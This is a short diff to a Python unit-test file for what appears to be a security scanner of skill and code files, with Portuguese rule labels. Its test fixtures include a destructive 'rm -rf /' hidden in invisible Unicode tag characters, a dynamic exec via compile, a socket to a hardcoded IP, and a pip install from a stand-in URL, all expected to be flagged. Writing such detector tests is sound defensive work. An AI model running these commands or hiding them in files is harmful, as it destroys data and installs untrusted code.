@@ -104,6 +104,12 @@ class T(unittest.TestCase):
         hidden = "".join(chr(0xE0000 + ord(c)) for c in "rm -rf /")
         self.check({"SKILL.md": SKILL + "oi" + hidden + "\n"}, "VERMELHO", "REVELA")
 
+    def test_regras_novas(self):
+        for codigo, regra in (("compile(x, '<c>', 'exec')\n", "COMPILA"), ('socket.create_connection(("198.51.100.10", 443))\n', "IPFIXO"),
+                              ("pip install https://x.invalid/a.whl\n", "PIPURL")):
+            self.check({"a.py": codigo}, "VERMELHO", regra)
+        self.check({"a.sh": "npm config set registry https://registry.npmjs.org\n"}, "VERDE")
+
 
 if __name__ == "__main__":
     unittest.main()
